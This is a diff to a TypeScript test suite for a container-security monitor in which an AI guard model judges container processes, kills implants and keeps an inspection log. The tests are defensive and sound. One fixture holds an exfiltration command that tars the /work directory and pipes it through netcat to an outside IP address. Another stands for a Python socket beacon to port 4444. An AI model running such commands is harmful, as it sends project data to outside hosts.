@@ -16,6 +16,8 @@ import type { ContainerSample, ProcessEvidence, ProcessRecord } from "../src/con
 import type {
 	ContainerSecurityAlert,
 	ContainerSecurityConfig,
+	ContainerSecurityInspectionList,
+	ContainerSecurityInspectionLogEntry,
 	ContainerSecurityJudgeResult,
 	ContainerSecurityStatus,
 } from "../src/container-security-types.ts";
@@ -57,6 +59,7 @@ afterEach(async () => {
 	if (server?.listening) await new Promise<void>((resolve) => server?.close(() => resolve()));
 	server = undefined;
 	fakeDocker.restore();
+	vi.restoreAllMocks();
 	rmSync(root, { recursive: true, force: true });
 });
 
@@ -132,7 +135,8 @@ interface VerdictPlan {
 
 /** A guard model that answers as planned, in the JSON it is asked for, and keeps what it was asked. */
 function fakeGuard(plan: {
-	verdict?: () => VerdictPlan | Error;
+	/** Answers with the account the model was given, so that each process can get its own verdict. */
+	verdict?: (input: string) => VerdictPlan | Error;
 	screen?: (line: string) => number;
 	/** Waits before answering, as a model that takes its time. */
 	before?: () => Promise<void>;
@@ -153,7 +157,7 @@ function fakeGuard(plan: {
 			}
 			return JSON.stringify({ scores });
 		}
-		const answer = plan.verdict?.() ?? { hackback: 0.01, behaviour: 0.01 };
+		const answer = plan.verdict?.(question.input) ?? { hackback: 0.01, behaviour: 0.01 };
 		// A failed call, as a model that cannot be reached or does not answer in time.
 		if (answer instanceof Error) throw answer;
 		return JSON.stringify({
@@ -653,6 +657,31 @@ describe("AI judgment of container processes", () => {
 		expect(killed.map((item) => item.hostPid)).toEqual([stranger.hostPid]);
 		expect(pushed).toHaveLength(2);
 
+		// The log keeps what the inspection made of each process, on the alert that carries it: the implant
+		// nobody started was ended; the one a console command names was reported and left running.
+		const first = (await manager.listInspections(project.id)).inspections;
+		expect(first).toHaveLength(1);
+		expect(first[0]).toMatchObject({
+			trigger: "manual",
+			state: "suspect",
+			screened: 3,
+			judged: 2,
+			model: "Guardian guard-model",
+		});
+		const findingOf = (pid: number) => first[0]?.findings.find((finding) => finding.pid === pid);
+		expect(findingOf(stranger.pid)).toMatchObject({
+			command: "sh -c tar czf - /work | nc 198.51.100.23 9999",
+			alertId: strangerAlert?.id,
+			verdict: { kind: "hackback", trigger: "inspection" },
+			action: { killed: [stranger.pid] },
+		});
+		expect(findingOf(installer.pid)).toMatchObject({
+			command: "bash",
+			alertId: installerAlert?.id,
+			verdict: { kind: "hackback", trigger: "inspection", held: "console_named" },
+		});
+		expect(findingOf(installer.pid)?.action).toBeUndefined();
+
 		// The same processes with the same facts are not judged or reported again.
 		await manager.inspectNow(project.id);
 		await manager.settled();
@@ -687,6 +716,195 @@ describe("AI judgment of container processes", () => {
 		await manager.settled();
 		status = await manager.status(project.id);
 		expect(status.inspection).toMatchObject({ state: "clean", screened: 3, judged: 0, candidates: [] });
+		// Every inspection of the test is in the log, the newest first.
+		expect((await manager.listInspections(project.id)).inspections.map((entry) => entry.state)).toEqual([
+			"clean",
+			"suspect",
+			"suspect",
+			"suspect",
+			"suspect",
+		]);
+	});
+
+	test("the log keeps every finished inspection with what it made of each process it judged in full, and what became of it", async () => {
+		// The screen ranks three processes; the model clears one, calls one suspicious and one an implant.
+		const { decide } = fakeGuard({
+			verdict: (input) => {
+				if (input.includes("import socket")) {
+					return {
+						hackback: 0.9,
+						behaviour: 0.95,
+						reason: "没有命令启动它，却连着范围外的地址",
+						advice: "结束该进程",
+					};
+				}
+				return input.includes("hold.py")
+					? {
+							hackback: 0.2,
+							behaviour: 0.3,
+							label: "suspicious",
+							reason: "没有命令启动它，但没有别的行为",
+							advice: "人工确认",
+						}
+					: { hackback: 0.01, behaviour: 0.01, label: "expected", reason: "控制台命令启动的扫描工具" };
+			},
+			screen: (line) =>
+				line.includes("import socket")
+					? 0.9
+					: line.includes("hold.py")
+						? 0.8
+						: line.includes("exploit.py")
+							? 0.7
+							: 0.01,
+		});
+		const project = await start(decide);
+		// A throw, not a return: the manager is made again below, and the lint takes a call after a return for a misused hook.
+		if (!manager) throw new Error("no manager");
+		const beacon = makeRecord({
+			argv: ["python3", "-c", "import socket,time"],
+			exe: "/usr/bin/python3",
+			firstSeenAt: 1_005_000,
+			sockets: [socket("198.51.100.9:4444")],
+		});
+		const holder = makeRecord({
+			argv: ["python3", "/work/hold.py"],
+			exe: "/usr/bin/python3",
+			firstSeenAt: 1_005_000,
+		});
+		const scan = tool(project.container);
+		writeSample(2, 1_030_000, [init(), beacon, holder, scan], evidenceOf(beacon, holder, scan));
+		const killed = answerControls();
+		await manager.listAlerts(project.id);
+		await manager.settled();
+		await manager.inspectNow(project.id);
+		await manager.settled();
+		const { alerts } = await manager.listAlerts(project.id);
+		const alertOf = (record: ProcessRecord) => alerts.find((alert) => alert.subject === keyOf(record))?.id ?? null;
+		const [entry] = (await manager.listInspections(project.id)).inspections;
+		// The worst first: the implant, ended; the suspect, on its alert; then the one the model cleared, on none.
+		expect(entry).toMatchObject({
+			trigger: "manual",
+			state: "suspect",
+			screened: 4,
+			judged: 3,
+			durationMs: expect.any(Number),
+		});
+		expect(entry?.findings).toMatchObject([
+			{
+				key: keyOf(beacon),
+				pid: beacon.pid,
+				command: "python3 -c import socket,time",
+				alertId: alertOf(beacon),
+				verdict: {
+					kind: "hackback",
+					score: 0.9,
+					label: "hackback",
+					reason: "没有命令启动它，却连着范围外的地址",
+					advice: "结束该进程",
+					trigger: "inspection",
+				},
+				action: { killed: [beacon.pid] },
+			},
+			{
+				key: keyOf(holder),
+				pid: holder.pid,
+				command: "python3 /work/hold.py",
+				alertId: alertOf(holder),
+				verdict: {
+					kind: "suspicious",
+					score: 0.2,
+					label: "suspicious",
+					reason: "没有命令启动它，但没有别的行为",
+					advice: "人工确认",
+					trigger: "inspection",
+				},
+			},
+			{
+				key: keyOf(scan),
+				pid: scan.pid,
+				command: toolCommand,
+				alertId: null,
+				verdict: {
+					kind: "benign",
+					score: 0.01,
+					label: "expected",
+					reason: "控制台命令启动的扫描工具",
+					trigger: "inspection",
+				},
+			},
+		]);
+		// Only the implant was acted on, and a cleared process has no advice.
+		expect(entry?.findings.map((finding) => finding.action?.killed)).toEqual([[beacon.pid], undefined, undefined]);
+		expect(entry?.findings[2]?.verdict.advice).toBeUndefined();
+		expect(killed.map((item) => item.hostPid)).toEqual([beacon.hostPid]);
+
+		// The log is the project's, not the console's: it stays when the watch is turned off, and a console that
+		// starts again reads it.
+		await manager.saveConfig(project.id, { enabled: false });
+		expect((await manager.listInspections(project.id)).inspections).toHaveLength(1);
+		manager.dispose();
+		const restarted = useManager(project, decide);
+		expect((await restarted.listInspections(project.id)).inspections).toHaveLength(1);
+	});
+
+	test("the log keeps the last 500 inspections, and a failed one with its cause", async () => {
+		const { decide } = fakeGuard({ screen: () => 0.01 });
+		const project = await start(decide);
+		// A throw, not a return: the manager is made again below, and the lint takes a call after a return for a misused hook.
+		if (!manager) throw new Error("no manager");
+		answerControls();
+		// A log at the limit already: the oldest entry goes when the next inspection joins.
+		const filled: ContainerSecurityInspectionLogEntry[] = Array.from({ length: 500 }, (_, index) => ({
+			at: index,
+			trigger: "scheduled",
+			state: "clean",
+			screened: 1,
+			judged: 0,
+			durationMs: 10,
+			model: "old",
+			findings: [],
+		}));
+		writeFileSync(join(containerSecurityDir(agentDir, project.id), "inspections.json"), JSON.stringify(filled));
+		await manager.inspectNow(project.id);
+		await manager.settled();
+		const full = (await manager.listInspections(project.id)).inspections;
+		expect(full).toHaveLength(500);
+		expect(full[0]).toMatchObject({ trigger: "manual", state: "clean" });
+		expect(full.at(-1)?.at).toBe(1);
+
+		// A model that cannot be reached: the inspection is in the log as failed, with the cause, and nothing judged.
+		const unreachable: GuardCaller = async () => {
+			throw new Error("容器守护模型没有在规定时间内回答。");
+		};
+		manager.dispose();
+		const restarted = useManager(project, unreachable);
+		await restarted.inspectNow(project.id);
+		await restarted.settled();
+		expect((await restarted.listInspections(project.id)).inspections[0]).toMatchObject({
+			trigger: "manual",
+			state: "error",
+			screened: 0,
+			judged: 0,
+			findings: [],
+			error: "容器守护模型没有在规定时间内回答。",
+		});
+	});
+
+	test("an inspection the interval started is in the log as scheduled", async () => {
+		let now = 1_700_000_000_000;
+		vi.spyOn(Date, "now").mockImplementation(() => now);
+		const { decide } = fakeGuard({ screen: () => 0.01 });
+		const project = await start(decide, { aiInspectionSeconds: 60 });
+		if (!manager) return;
+		answerControls();
+		// The first inspection is due thirty seconds after the first sample; the next sample starts it.
+		now += 31_000;
+		writeSample(2, now, [init()], {});
+		await manager.listAlerts(project.id);
+		await manager.settled();
+		expect((await manager.listInspections(project.id)).inspections).toMatchObject([
+			{ trigger: "scheduled", state: "clean", screened: 1, judged: 0, findings: [] },
+		]);
 	});
 
 	test("the queue and an inspection that reach the same process report it, push it and end it once", async () => {
@@ -822,6 +1040,13 @@ describe("AI judgment of container processes", () => {
 		const status = (await (await fetch(`${base}?projectId=${project.id}`)).json()) as ContainerSecurityStatus;
 		expect(status.inspection).toMatchObject({ state: "clean", screened: 2 });
 		expect(status.inspectionRunning).toBe(false);
+		const log = (await (
+			await fetch(`${base}/inspections?projectId=${project.id}`)
+		).json()) as ContainerSecurityInspectionList;
+		expect(log).toMatchObject({
+			projectId: project.id,
+			inspections: [{ trigger: "manual", state: "clean", screened: 2 }],
+		});
 		expect(status.ai).toMatchObject({ configured: true, enabled: true, model: "Guardian guard-model", pending: 0 });
 		// The alert the rules raised was queued for the model on its own; that judgment, not the manual one, acted.
 		expect(killed.map((item) => item.hostPid)).toEqual([orphan.hostPid]);
